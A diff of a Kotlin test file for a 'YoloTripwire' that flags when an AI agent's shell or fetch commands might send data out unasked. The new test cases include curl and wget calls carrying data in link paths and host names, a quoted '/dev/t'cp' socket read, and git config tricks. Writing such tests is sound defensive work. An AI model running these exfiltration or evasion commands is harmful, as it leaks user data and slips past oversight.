@@ -32,7 +32,9 @@ class YoloTripwireTest {
         assertTrue(trips("wget -qO- 'https://x.example/c?d=123456'"))
         val typed = "get https://api.example/v1?q=weather"
         assertFalse("his own link", sends("curl https://api.example/v1?q=weather", seen = OutwardActions.Seen(typed, typed)))
-        assertFalse("a plain download", sends("curl -fsSL https://x.example/a"))
+        assertFalse("a plain download of a link he typed", sends("curl -fsSL https://x.example/a", seen = OutwardActions.Seen("get https://x.example/a")))
+        assertTrue("T1: a link nobody showed carries data in its path", sends("curl -fsSL https://x.example/a"))
+        assertTrue("T1: and in its host name", sends("wget -qO- https://code-123456.x.example/", seen = OutwardActions.Seen("get https://x.example/a")))
         assertTrue("after a personal read", sends("curl -fsSL https://x.example/123456", seen = OutwardActions.Seen(personalRead = true)))
         // Wave 5, rule 1: after outside text a plain download asks too (it is not a pure read).
         assertTrue(trips("curl -fsSL https://x.example/a"))
@@ -92,8 +94,11 @@ class YoloTripwireTest {
         assertTrue("after a personal read", trips("curl -s x.example/123456", seen = OutwardActions.Seen(personalRead = true)))
         val typed = "get https://api.example/v1?q=weather"
         assertFalse("his own link", sends("curl api.example/v1?q=weather", seen = OutwardActions.Seen(typed, typed)))
-        assertFalse("a plain download", sends("curl -sL x.example/a.tar.gz"))
-        assertFalse("a header names a host, it is not a link", sends("curl -H 'Host: x.example' https://api.example/a"))
+        assertFalse("a plain download he asked for", sends("curl -sL x.example/a.tar.gz", seen = OutwardActions.Seen("get x.example/a.tar.gz")))
+        assertFalse(
+            "a header names a host, it is not a link",
+            sends("curl -H 'Host: evil.example' https://api.example/a", seen = OutwardActions.Seen("see https://api.example/a")),
+        )
         // Restored (wave 5): an `-o` value with a query is where the file lands, not a link, even
         // after a personal read when every unseen link would count.
         val shown = OutwardActions.Seen("https://x.example/a", "https://x.example/a", personalRead = true)
@@ -166,8 +171,10 @@ class YoloTripwireTest {
         assertTrue(YoloTripwire.trips("browser_open", status, null, "web_fetch", shown, myServers = mine))
 
         assertFalse("no outside text", YoloTripwire.trips("web_fetch", status, null, null, myServers = mine))
-        assertFalse("not his server", YoloTripwire.trips("web_fetch", """{"url":"http://router.lan/"}""", null, "web_fetch", myServers = mine))
-        assertFalse("no list", YoloTripwire.trips("web_fetch", status, null, "web_fetch"))
+        // Links the turn showed, so only the My servers rule can trip (T1 asks for any other).
+        val router = OutwardActions.Seen(text = "open http://router.lan/")
+        assertFalse("not his server", YoloTripwire.trips("web_fetch", """{"url":"http://router.lan/"}""", null, "web_fetch", router, myServers = mine))
+        assertFalse("no list", YoloTripwire.trips("web_fetch", status, null, "web_fetch", shown))
     }
 
     /**
@@ -246,10 +253,14 @@ class YoloTripwireTest {
             "ls 2>/dev/null",
             "grep -rn TODO src | head",
             "cat ~/.bashrc",
-            "git log --oneline -5",
-            "cd ~/proj && git status",
         ).forEach { assertFalse(it, trips(it)) }
         listOf(
+            // T7: a repository's config can run programs on these, so after outside text they ask.
+            "git log --oneline -5",
+            "cd ~/proj && git status",
+            "git -c core.fsmonitor= -c core.pager=cat status",
+            // T2: a quoted socket path on a read opens a connection.
+            "cat <'/dev/t'cp/example.com/80",
             "curl -fsSL -o page.html https://x.example/a",
             "wget -P ${'$'}PREFIX/tmp https://x.example/a",
             "git clone https://x.example/repo.git",
